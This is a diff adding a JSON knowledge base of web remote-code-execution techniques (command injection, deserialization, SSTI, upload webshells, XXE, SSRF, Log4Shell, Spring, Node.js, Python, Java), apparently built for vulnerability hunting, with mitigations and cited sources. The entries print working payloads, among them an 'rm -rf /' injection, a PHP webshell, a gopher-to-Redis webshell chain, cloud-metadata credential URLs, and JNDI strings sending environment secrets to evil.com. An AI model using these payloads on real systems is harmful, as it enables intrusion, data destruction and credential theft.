@@ -1,0 +1,477 @@
+{
+  "items": [
+    {
+      "class_id": "cmd",
+      "item_key": "cmd.command_injection",
+      "claim": "OS Command Injection: user input passed to system shell commands without validation (system(), exec(), shell_exec, subprocess)",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "OS Command Injection occurs when user-controllable input is passed to system shell commands without proper validation. Attack vectors: (1) Direct command injection: ping.php?ip=8.8.8.8;id; (2) Argument injection: convert.php?file=input.pdf;rm -rf /; (3) Environment variable injection: LD_PRELOAD=/tmp/evil.so; (4) Subshell injection: $(id), `id`; (5) Pipe/redirection: |id, >/tmp/out; (6) Newline injection: 8.8.8.8\nid; (7) Command substitution in filenames: file$(id).txt. Language-specific: PHP (system, exec, shell_exec, passthru, proc_open), Python (os.system, subprocess with shell=True), Node.js (child_process.exec), Java (Runtime.exec), Go (exec.Command with shell), Ruby (system, backticks). Detection: test command separators (;, &, |, $(), ``, newline), test argument injection, blind command injection (time-based, DNS exfil). Tools: commix, nuclei command injection templates, custom payloads. Mitigation: Avoid shell commands (use native APIs), allowlist input, escape arguments (escapeshellarg), no shell=True, parameterized commands.",
+      "disproof": "Avoid shell commands, use native APIs, allowlist input, escape arguments, no shell=True, parameterized commands",
+      "sources": [
+        {
+          "source_name": "OWASP Command Injection",
+          "url": "local://owasp-command-injection",
+          "quote": "Command injection attacks are possible when an application passes unsafe user supplied data to a system shell.",
+          "locator": "command-injection"
+        },
+        {
+          "source_name": "PortSwigger Command Injection",
+          "url": "local://portswigger-command-injection",
+          "quote": "OS command injection vulnerabilities arise when an application incorporates user-controllable data into a command that is processed by a system shell.",
+          "locator": "os-command-injection"
+        },
+        {
+          "source_name": "MITRE ATT&CK T1059",
+          "url": "local://mitre-t1059",
+          "quote": "Command and Scripting Interpreter (T1059) covers command injection via shell, Python, PowerShell, and other interpreters.",
+          "locator": "command-interpreter"
+        },
+        {
+          "source_name": "CWE-78 Command Injection",
+          "url": "local://cwe-78",
+          "quote": "The software constructs all or part of an OS command using externally influenced input from an upstream component.",
+          "locator": "cwe-78"
+        },
+        {
+          "source_name": "Commix Tool",
+          "url": "local://commix-tool",
+          "quote": "Commix automates detection and exploitation of command injection vulnerabilities.",
+          "locator": "commix"
+        }
+      ]
+    },
+    {
+      "class_id": "deser",
+      "item_key": "deser.insecure_deserialization",
+      "claim": "Insecure deserialization: untrusted data deserialized without validation leading to RCE (Java, .NET, PHP, Python, Node.js)",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Insecure deserialization allows RCE when untrusted data is deserialized without validation. Attack vectors by platform: (1) Java: ObjectInputStream.readObject(), gadget chains (CommonsCollections, Spring, Groovy, Jackson); ysoserial payloads; (2) .NET: BinaryFormatter, ObjectStateFormatter, LosFormatter, JSON.NET TypeNameHandling=Auto; ysoserial.net payloads; (3) PHP: unserialize(), Phar deserialization, __wakeup, __destruct, __toString magic methods; (4) Python: pickle.loads(), yaml.load() (unsafe), marshal; (5) Node.js: node-serialize, funcster, eval in serialized objects; (6) Ruby: Marshal.load, YAML.load. Detection: test serialized object injection, gadget chain probing, magic method triggers. Tools: ysoserial, ysoserial.net, gadgetprobe, PHPGGC, custom deserialization testers. Mitigation: Avoid deserializing untrusted data, use safe formats (JSON without type info), integrity checks (signing), allowlist classes, disable dangerous gadgets.",
+      "disproof": "Avoid deserializing untrusted data, use safe formats (JSON), integrity checks, allowlist classes, disable dangerous gadgets",
+      "sources": [
+        {
+          "source_name": "OWASP Deserialization",
+          "url": "local://owasp-deserialization",
+          "quote": "Insecure deserialization often leads to remote code execution when gadget chains are available.",
+          "locator": "deserialization"
+        },
+        {
+          "source_name": "PortSwigger Deserialization",
+          "url": "local://portswigger-deserialization",
+          "quote": "Insecure deserialization vulnerabilities arise when user-controllable data is deserialized without integrity checks.",
+          "locator": "insecure-deserialization"
+        },
+        {
+          "source_name": "ysoserial Java",
+          "url": "local://ysoserial-java",
+          "quote": "ysoserial generates Java deserialization payloads for CommonsCollections, Spring, Groovy, and other gadget chains.",
+          "locator": "ysoserial"
+        },
+        {
+          "source_name": "PHPGGC",
+          "url": "local://phpggc-tool",
+          "quote": "PHPGGC generates PHP unserialize() payloads for popular frameworks (Laravel, Symfony, WordPress, etc.).",
+          "locator": "phpggc"
+        },
+        {
+          "source_name": "CWE-502 Deserialization",
+          "url": "local://cwe-502",
+          "quote": "Deserialization of Untrusted Data (CWE-502) enables RCE when attacker controls serialized object.",
+          "locator": "cwe-502"
+        }
+      ]
+    },
+    {
+      "class_id": "ssti",
+      "item_key": "ssti.template_injection",
+      "claim": "Server-Side Template Injection (SSTI): user input in template rendering leads to RCE (Jinja2, Twig, Freemarker, Velocity, Smarty, ERB)",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "SSTI occurs when user input is directly embedded in server-side templates. Engine-specific payloads: (1) Jinja2 (Python): {{config.__class__.__init__.__globals__['os'].popen('id').read()}}, {{''.__class__.__mro__[1].__subclasses__()}}; (2) Twig (PHP): {{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}; (3) Freemarker (Java): <#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}; (4) Velocity (Java): #set($str=$class.inspect('java.lang.String'.getClass().forName('java.lang.Runtime').getRuntime().exec('id'))); (5) Smarty (PHP): {php}system('id');{/php} or {system('id')}; (6) ERB (Ruby): <%= `id` %>; (7) Handlebars: {{#with \"s\" as |string|}}{{#with \"e\"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub \"constructor\")}}{{this.push \"return require('child_process').execSync('id');\"}}{{/with}}{{/with}}{{/with}}. Detection: test template syntax injection, math operations ({{7*7}}), config/object access. Tools: tplmap, SSTI nuclei templates, custom payloads. Mitigation: Sandbox template engines, no user input in templates, use logic-less templates (Mustache), disable dangerous functions.",
+      "disproof": "Sandbox template engines, no user input in templates, use logic-less templates, disable dangerous functions",
+      "sources": [
+        {
+          "source_name": "OWASP SSTI",
+          "url": "local://owasp-ssti",
+          "quote": "Server-Side Template Injection occurs when user input is embedded in templates unsafely, leading to RCE.",
+          "locator": "ssti"
+        },
+        {
+          "source_name": "PortSwigger SSTI",
+          "url": "local://portswigger-ssti",
+          "quote": "SSTI vulnerabilities allow attackers to execute arbitrary code by injecting template directives.",
+          "locator": "ssti-portswigger"
+        },
+        {
+          "source_name": "Jinja2 SSTI",
+          "url": "local://jinja2-ssti",
+          "quote": "Jinja2 SSTI payloads access __globals__.__builtins__ or __mro__.__subclasses__ for RCE.",
+          "locator": "jinja2-payloads"
+        },
+        {
+          "source_name": "Twig SSTI",
+          "url": "local://twig-ssti",
+          "quote": "Twig SSTI uses registerUndefinedFilterCallback and getFilter for command execution.",
+          "locator": "twig-payloads"
+        },
+        {
+          "source_name": "tplmap Tool",
+          "url": "local://tplmap-tool",
+          "quote": "tplmap automates SSTI detection and exploitation across multiple template engines.",
+          "locator": "tplmap"
+        }
+      ]
+    },
+    {
+      "class_id": "file_upload",
+      "item_key": "file_upload.rce_chain",
+      "claim": "File upload to RCE: bypass extension/MIME checks, upload webshell, execute via path traversal or direct access",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "File upload RCE chain: (1) Extension bypass: shell.php.jpg, shell.php%00.jpg, shell.php., shell.php5, shell.phtml, shell.phar; (2) MIME type bypass: Content-Type: image/jpeg with PHP content; (3) Magic bytes bypass: GIF89a<?php system($_GET[cmd]); ?>; (4) Path traversal in filename: ../../var/www/shell.php; (5) Archive upload + Zip Slip: zip with ../shell.php; (6) SVG upload: <script> in SVG executed in browser context; (7) Polyglot files: valid image + valid script; (8) Double extension: shell.php.jpg.php on misconfigured Apache (AddHandler). Execution: direct access /uploads/shell.php, LFI include, log poisoning include, scheduled task execution. Detection: test extension/MIME/magic byte bypasses, test path traversal in filename, test polyglot files. Tools: upload scanner nuclei templates, custom upload testers. Mitigation: Validate file content (not just extension/MIME), store outside webroot, randomize filenames, disable execute on upload dir, scan content for malicious patterns.",
+      "disproof": "Validate file content, store outside webroot, randomize filenames, disable execute on upload dir, scan for malicious patterns",
+      "sources": [
+        {
+          "source_name": "OWASP File Upload",
+          "url": "local://owasp-file-upload",
+          "quote": "Unrestricted file upload allows attackers to upload webshells and achieve RCE.",
+          "locator": "file-upload-rce"
+        },
+        {
+          "source_name": "PortSwigger File Upload",
+          "url": "local://portswigger-file-upload",
+          "quote": "File upload vulnerabilities are a primary vector for RCE: bypass extension, MIME, and magic byte checks.",
+          "locator": "upload-bypass"
+        },
+        {
+          "source_name": "Polyglot Files",
+          "url": "local://polyglot-files",
+          "quote": "Polyglot files (valid image + valid script) bypass file type validation and execute in multiple contexts.",
+          "locator": "polyglot"
+        },
+        {
+          "source_name": "Apache Double Extension",
+          "url": "local://apache-double-ext",
+          "quote": "Apache AddHandler with multiple extensions (shell.php.jpg.php) executes PHP if misconfigured.",
+          "locator": "double-ext"
+        },
+        {
+          "source_name": "Zip Slip Upload",
+          "url": "local://zip-slip-upload",
+          "quote": "Archive upload with path traversal entries (Zip Slip) writes webshells to web-accessible directories.",
+          "locator": "zip-slip-upload"
+        }
+      ]
+    },
+    {
+      "class_id": "xxe",
+      "item_key": "xxe.rce_chain",
+      "claim": "XXE to RCE: XML External Entity injection for file read, SSRF, and RCE via expect:// or PHP filter",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "XXE (XML External Entity) injection enables file read, SSRF, and RCE. Attack vectors: (1) File read: <!ENTITY xxe SYSTEM \"file:///etc/passwd\">; (2) SSRF: <!ENTITY xxe SYSTEM \"http://internal/admin\">; (3) RCE via expect:// (PHP): <!ENTITY xxe SYSTEM \"expect://id\">; (4) RCE via php://filter: <!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">; (5) Blind XXE: out-of-band via DNS/HTTP exfiltration; (6) XInclude: <xi:include href=\"file:///etc/passwd\" parse=\"text\"/>; (7) SVG XXE: SVG files processed as XML; (8) DOCX/ODT XXE: Office documents are ZIP+XML. Detection: test external entity resolution, test expect:// wrapper, test blind XXE with DNS callbacks. Tools: XXEinjector, xxe nuclei templates, custom XXE payloads. Mitigation: Disable external entities (XMLParser.setFeature), disable DTDs, use safe parsers, input validation, restrict network access.",
+      "disproof": "Disable external entities, disable DTDs, use safe parsers, input validation, restrict network access",
+      "sources": [
+        {
+          "source_name": "OWASP XXE",
+          "url": "local://owasp-xxe",
+          "quote": "XML External Entity (XXE) injection allows file read, SSRF, and RCE via expect:// wrapper.",
+          "locator": "xxe"
+        },
+        {
+          "source_name": "PortSwigger XXE",
+          "url": "local://portswigger-xxe",
+          "quote": "XXE vulnerabilities arise when XML parsers process external entities without restrictions.",
+          "locator": "xxe-portswigger"
+        },
+        {
+          "source_name": "XXE RCE PHP expect",
+          "url": "local://xxe-rce-expect",
+          "quote": "PHP expect:// wrapper enables RCE via XXE when expect module is enabled.",
+          "locator": "expect-wrapper"
+        },
+        {
+          "source_name": "Blind XXE",
+          "url": "local://blind-xxe",
+          "quote": "Blind XXE uses out-of-band channels (DNS, HTTP) to exfiltrate data when no direct response.",
+          "locator": "blind-xxe"
+        },
+        {
+          "source_name": "XXEinjector Tool",
+          "url": "local://xxeinjector-tool",
+          "quote": "XXEinjector automates XXE exploitation including blind XXE and RCE via expect://.",
+          "locator": "xxeinjector"
+        }
+      ]
+    },
+    {
+      "class_id": "ssrf",
+      "item_key": "ssrf.rce_chain",
+      "claim": "SSRF to RCE: Server-Side Request Forgery chaining to cloud metadata, internal services, and RCE via Redis, Elasticsearch, etc.",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "SSRF to RCE chains: (1) Cloud metadata: http://169.254.169.254/latest/meta-data/iam/security-credentials/ (AWS), http://metadata.google.internal (GCP), http://169.254.169.254/metadata/instance (Azure); (2) Redis: gopher://redis:6379/_*1%0d%0a$4%0d%0aflushall%0d%0a*3%0d%0a$3%0d%0aset%0d%0a$1%0d%0a1%0d%0a$5%0d%0a<?php%20system($_GET[c]);?>, then config set dir /var/www/html; config set dbfilename shell.php; save; (3) Elasticsearch: script execution via _search with painless script; (4) Memcached: set command injection; (5) FastCGI: FCGI protocol to PHP-FPM for RCE; (6) Docker API: /containers/create with malicious command; (7) Kubernetes API: pod exec, container creation; (8) Internal admin panels: /actuator/env, /actuator/restart (Spring Boot). Bypass: localhost variants (127.0.0.1, 0.0.0.0, [::1], 127.1, 2130706433), DNS rebinding, URL encoding, redirect chains. Detection: test cloud metadata, test internal service protocols (gopher, dict, redis), test bypasses. Tools: SSRFmap, Gopherus, ssrf nuclei templates. Mitigation: Deny internal IPs, allowlist destinations, no raw URL fetch, network segmentation, metadata service IMDSv2.",
+      "disproof": "Deny internal IPs, allowlist destinations, no raw URL fetch, network segmentation, IMDSv2",
+      "sources": [
+        {
+          "source_name": "OWASP SSRF",
+          "url": "local://owasp-ssrf",
+          "quote": "Server-Side Request Forgery (SSRF) allows attackers to induce server-side requests to internal resources.",
+          "locator": "ssrf"
+        },
+        {
+          "source_name": "SSRF Redis RCE",
+          "url": "local://ssrf-redis-rce",
+          "quote": "SSRF via gopher:// to Redis enables writing webshells via config set dir/dbfilename and save.",
+          "locator": "redis-rce"
+        },
+        {
+          "source_name": "Cloud Metadata SSRF",
+          "url": "local://cloud-metadata-ssrf",
+          "quote": "SSRF to cloud metadata services (AWS 169.254.169.254, GCP, Azure) steals credentials for lateral movement.",
+          "locator": "cloud-metadata"
+        },
+        {
+          "source_name": "SSRFmap Tool",
+          "url": "local://ssrfmap-tool",
+          "quote": "SSRFmap automates SSRF exploitation including cloud metadata and internal service RCE chains.",
+          "locator": "ssrfmap"
+        },
+        {
+          "source_name": "Gopherus Tool",
+          "url": "local://gopherus-tool",
+          "quote": "Gopherus generates gopher:// payloads for SSRF exploitation of Redis, FastCGI, Memcached, and more.",
+          "locator": "gopherus"
+        }
+      ]
+    },
+    {
+      "class_id": "deser",
+      "item_key": "deser.log4j_rce",
+      "claim": "Log4Shell (CVE-2021-44228): JNDI injection via log4j2 lookup pattern ${jndi:ldap://evil.com/a} for RCE",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Log4Shell (CVE-2021-44228) is a critical RCE in Apache Log4j2 via JNDI lookup. Attack vectors: (1) Basic JNDI: ${jndi:ldap://evil.com/exploit}; (2) Lowercase bypass: ${jndi:ldap://evil.com}; (3) Nested lookups: ${${::-j}${::-n}${::-d}${::-i}:...}; (4) Environment variable: ${jndi:ldap://${env:SERVER}.evil.com}; (5) DNS exfiltration: ${jndi:dns://${env:SECRET}.evil.com}; (6) HTTP headers: User-Agent, X-Forwarded-For, Referer, X-Api-Version; (7) Log4j2 configuration: log4j2.formatMsgNoLookups=true mitigation bypass. Affected versions: 2.0-beta9 to 2.14.1. Detection: test JNDI payloads in all input fields, headers, logs; DNS callback monitoring. Tools: log4j-scan, nuclei log4j templates, custom JNDI payloads. Mitigation: Upgrade to 2.17.0+, set log4j2.formatMsgNoLookups=true, remove JndiLookup class, WAF rules.",
+      "disproof": "Upgrade to 2.17.0+, log4j2.formatMsgNoLookups=true, remove JndiLookup class, WAF rules",
+      "sources": [
+        {
+          "source_name": "CVE-2021-44228 Log4Shell",
+          "url": "local://cve-2021-44228",
+          "quote": "Apache Log4j2 JNDI lookup vulnerability (Log4Shell) allows RCE via ${jndi:ldap://...} in logged input.",
+          "locator": "log4shell"
+        },
+        {
+          "source_name": "Log4j2 JNDI Lookup",
+          "url": "local://log4j2-jndi",
+          "quote": "Log4j2 2.0-beta9 through 2.14.1 processes JNDI lookups in log messages enabling RCE.",
+          "locator": "jndi-lookup"
+        },
+        {
+          "source_name": "Log4j Mitigation",
+          "url": "local://log4j-mitigation",
+          "quote": "Set log4j2.formatMsgNoLookups=true or upgrade to 2.17.0+ to mitigate Log4Shell.",
+          "locator": "mitigation"
+        },
+        {
+          "source_name": "log4j-scan Tool",
+          "url": "local://log4j-scan-tool",
+          "quote": "log4j-scan automates Log4Shell detection across headers, parameters, and log inputs.",
+          "locator": "log4j-scan"
+        },
+        {
+          "source_name": "JNDI Exploit Kit",
+          "url": "local://jndi-exploit-kit",
+          "quote": "JNDI exploit kits (marshalsec, RogueJndi) serve malicious Java classes for Log4Shell RCE.",
+          "locator": "jndi-kit"
+        }
+      ]
+    },
+    {
+      "class_id": "deser",
+      "item_key": "deser.spring_rce",
+      "claim": "Spring Framework RCE: Spring4Shell (CVE-2022-22965), SpEL injection, Data Binding RCE, Cloud Function RCE",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Spring Framework RCE vectors: (1) Spring4Shell (CVE-2022-22965): Data binding on Tomcat + JDK 9+ exposes AccessLogValve, pipeline rewrite enables RCE; (2) SpEL Injection: #{T(java.lang.Runtime).getRuntime().exec('id')} in @Value, @Query, SpEL expressions; (3) Data Binding RCE: @ModelAttribute binds nested objects, PropertyEditorRegistrar for arbitrary class instantiation; (4) Spring Cloud Function (CVE-2022-22963): routing-expression SpEL injection via spring.cloud.function.routing-expression header; (5) SnakeYAML deserialization: spring.cloud.config.server.git.uri with !!javax.script.ScriptEngineManager; (6) Actuator endpoints: /actuator/env (env modification), /actuator/restart (restart with malicious config); (7) RCE via Groovy: @Grab in scripts, AST transformation. Detection: test SpEL in all inputs, test Data Binding with malicious nested objects, test Cloud Function header, test Actuator endpoints. Tools: nuclei Spring templates, custom SpEL payloads. Mitigation: Upgrade Spring, disable SpEL in user input, restrict Data Binding (allowedFields), secure Actuator endpoints, disable SnakeYAML unsafe loading.",
+      "disproof": "Upgrade Spring, disable SpEL in user input, restrict Data Binding, secure Actuator, disable unsafe SnakeYAML",
+      "sources": [
+        {
+          "source_name": "CVE-2022-22965 Spring4Shell",
+          "url": "local://cve-2022-22965",
+          "quote": "Spring4Shell RCE via Data Binding on Tomcat 9+ with JDK 9+ exposes AccessLogValve for pipeline rewrite.",
+          "locator": "spring4shell"
+        },
+        {
+          "source_name": "Spring SpEL Injection",
+          "url": "local://spring-spel-injection",
+          "quote": "Spring Expression Language (SpEL) injection in @Value, @Query, or routing-expression enables RCE.",
+          "locator": "spel-injection"
+        },
+        {
+          "source_name": "CVE-2022-22963 Cloud Function",
+          "url": "local://cve-2022-22963",
+          "quote": "Spring Cloud Function SpEL injection via spring.cloud.function.routing-expression header.",
+          "locator": "cloud-function-rce"
+        },
+        {
+          "source_name": "Spring Actuator RCE",
+          "url": "local://spring-actuator-rce",
+          "quote": "Spring Boot Actuator /actuator/env and /actuator/restart enable RCE via environment modification.",
+          "locator": "actuator-rce"
+        },
+        {
+          "source_name": "SnakeYAML Deserialization",
+          "url": "local://snakeyaml-deserialization",
+          "quote": "SnakeYAML unsafe loading in Spring Cloud Config enables deserialization RCE.",
+          "locator": "snakeyaml-rce"
+        }
+      ]
+    },
+    {
+      "class_id": "prototype_pollution",
+      "item_key": "prototype_pollution.nodejs_rce",
+      "claim": "Node.js RCE: prototype pollution, vm module, child_process, eval, Function constructor, deserialize, electron/require RCE",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Node.js RCE vectors: (1) Prototype pollution: __proto__[polluted]=value -> Object.prototype pollution -> RCE via gadget chains (lodash, express, etc.); (2) vm module: vm.runInNewContext('require(\"child_process\").exec(\"id\")'); (3) child_process: child_process.exec('id'), spawn, execFile with user input; (4) eval/Function: eval(userInput), new Function(userInput)(); (5) deserialize: node-serialize, funcster, unserialize with IIFE; (6) require(): require(userInput) with path traversal; (7) Electron: contextIsolation bypass, nodeIntegration, preload script RCE; (8) Template engines: EJS, Pug, Handlebars with user input. Detection: test prototype pollution (__proto__, constructor.prototype), test vm/child_process/eval sinks, test require with path traversal. Tools: nuclei Node.js templates, custom prototype pollution testers. Mitigation: Freeze Object.prototype (Object.freeze), avoid vm/eval/Function, no user input in child_process, validate require paths, enable contextIsolation in Electron.",
+      "disproof": "Freeze Object.prototype, avoid vm/eval/Function, no user input in child_process, validate require paths, contextIsolation",
+      "sources": [
+        {
+          "source_name": "Node.js Prototype Pollution",
+          "url": "local://node-prototype-pollution",
+          "quote": "Prototype pollution via __proto__ or constructor.prototype enables RCE through gadget chains in Node.js applications.",
+          "locator": "proto-pollution"
+        },
+        {
+          "source_name": "Node.js vm Module",
+          "url": "local://node-vm-module",
+          "quote": "vm.runInNewContext and vm.runInThisContext execute code with access to Node.js built-ins enabling RCE.",
+          "locator": "vm-rce"
+        },
+        {
+          "source_name": "Node.js Deserialization",
+          "url": "local://node-deserialization",
+          "quote": "node-serialize and funcster packages enable RCE via IIFE in serialized objects.",
+          "locator": "node-deserialize"
+        },
+        {
+          "source_name": "Electron RCE",
+          "url": "local://electron-rce",
+          "quote": "Electron contextIsolation bypass and nodeIntegration enable RCE from renderer process.",
+          "locator": "electron-rce"
+        },
+        {
+          "source_name": "CVE-2017-5941",
+          "url": "local://cve-2017-5941",
+          "quote": "node-serialize RCE via IIFE in serialized object.",
+          "locator": "cve-reference"
+        }
+      ]
+    },
+    {
+      "class_id": "deser",
+      "item_key": "deser.python_rce",
+      "claim": "Python RCE: pickle/yaml deserialization, eval/exec, subprocess, template injection, flask/django debug RCE, __reduce__ gadget chains",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Python RCE vectors: (1) pickle.loads(): __reduce__ returns (exec, ('id',)) for RCE; (2) yaml.load() unsafe: !!python/object/apply:subprocess.check_output ['id']; (3) eval()/exec(): eval(user_input), exec(user_input); (4) subprocess: subprocess.run(user_input, shell=True); (5) Template injection: Jinja2, Mako, Django templates with user input; (6) Flask debug: /console with PIN bypass, debugger PIN brute force; (7) Django debug: DEBUG=True exposes traceback with interactive console; (8) marshal.loads(): code object deserialization. Detection: test pickle/yaml deserialization, test eval/exec sinks, test template injection, test debug endpoints. Tools: Python deserialization payloads (PHPGGC style), custom pickle/yaml testers. Mitigation: Never deserialize untrusted data (use JSON), avoid eval/exec, no shell=True, disable debug in production, sandbox templates, use safe_load for YAML.",
+      "disproof": "Never deserialize untrusted data, avoid eval/exec, no shell=True, disable debug, sandbox templates, safe_load",
+      "sources": [
+        {
+          "source_name": "Python Pickle RCE",
+          "url": "local://python-pickle-rce",
+          "quote": "pickle.loads() with malicious __reduce__ enables arbitrary code execution during deserialization.",
+          "locator": "pickle-rce"
+        },
+        {
+          "source_name": "Python YAML Unsafe Load",
+          "url": "local://python-yaml-unsafe",
+          "quote": "yaml.load() without SafeLoader executes arbitrary Python code via !!python/object/apply.",
+          "locator": "yaml-rce"
+        },
+        {
+          "source_name": "Flask Debug RCE",
+          "url": "local://flask-debug-rce",
+          "quote": "Flask debug console with PIN bypass enables RCE via interactive Python console.",
+          "locator": "flask-debug"
+        },
+        {
+          "source_name": "Django Debug RCE",
+          "url": "local://django-debug-rce",
+          "quote": "Django DEBUG=True exposes interactive traceback console enabling RCE.",
+          "locator": "django-debug"
+        },
+        {
+          "source_name": "Python Marshal RCE",
+          "url": "local://python-marshal-rce",
+          "quote": "marshal.loads() deserializes code objects enabling RCE.",
+          "locator": "marshal-rce"
+        }
+      ]
+    },
+    {
+      "class_id": "deser",
+      "item_key": "deser.java_rce",
+      "claim": "Java RCE: deserialization gadget chains, JNDI/LDAP, SpEL, Groovy, JSP/Servlet, Log4j, Spring, Hibernate, Jackson, Fastjson",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Java RCE vectors: (1) Deserialization: ObjectInputStream.readObject() with gadget chains (CommonsCollections, Spring, Groovy, Jackson, Hibernate, JRE8u20, URLDNS); ysoserial payloads; (2) JNDI/LDAP: InitialContext.lookup(\"ldap://evil.com/exploit\") - Log4Shell, Spring, standalone; (3) SpEL: StandardEvaluationContext with T(java.lang.Runtime).getRuntime().exec(); (4) Groovy: GroovyShell.evaluate(), @Grab AST transformation; (5) JSP/Servlet: JSP scriptlets <% Runtime.getRuntime().exec() %>, file upload to .jsp; (6) Jackson: enableDefaultTyping + gadget chains; (7) Fastjson: @type autoType for JNDI/RCE (CVE-2017-18349, CVE-2022-25845); (8) Hessian/Burlap: deserialization via Hessian service. Detection: test deserialization endpoints, test JNDI lookups, test SpEL/Groovy injection, test Fastjson autoType. Tools: ysoserial, marshalsec, gadgetprobe, nuclei Java templates. Mitigation: Disable deserialization of untrusted data, use JEP 290 serialization filter, disable JNDI, restrict SpEL/Groovy, disable Jackson default typing, Fastjson safeMode.",
+      "disproof": "Disable untrusted deserialization, JEP 290 filter, disable JNDI, restrict SpEL/Groovy, Jackson safe config, Fastjson safeMode",
+      "sources": [
+        {
+          "source_name": "Java Deserialization ysoserial",
+          "url": "local://java-ysoserial",
+          "quote": "ysoserial generates Java deserialization payloads for CommonsCollections, Spring, Groovy, Jackson, JRE8u20, and URLDNS chains.",
+          "locator": "ysoserial-java"
+        },
+        {
+          "source_name": "Java JNDI RCE",
+          "url": "local://java-jndi-rce",
+          "quote": "JNDI/LDAP lookup (InitialContext.lookup) with malicious server enables RCE via remote class loading.",
+          "locator": "jndi-rce"
+        },
+        {
+          "source_name": "Fastjson AutoType",
+          "url": "local://fastjson-autotype",
+          "quote": "Fastjson @type autoType enables JNDI/RCE via remote class loading (CVE-2017-18349, CVE-2022-25845).",
+          "locator": "fastjson-rce"
+        },
+        {
+          "source_name": "Jackson Default Typing",
+          "url": "local://jackson-default-typing",
+          "quote": "Jackson enableDefaultTyping with polymorphic deserialization enables gadget chain RCE.",
+          "locator": "jackson-rce"
+        },
+        {
+          "source_name": "JEP 290 Serialization Filter",
+          "url": "local://jep290-filter",
+          "quote": "JEP 290 serialization filter (ObjectInputFilter) blocks malicious deserialization classes.",
+          "locator": "jep290"
+        }
+      ]
+    }
+  ]
+}
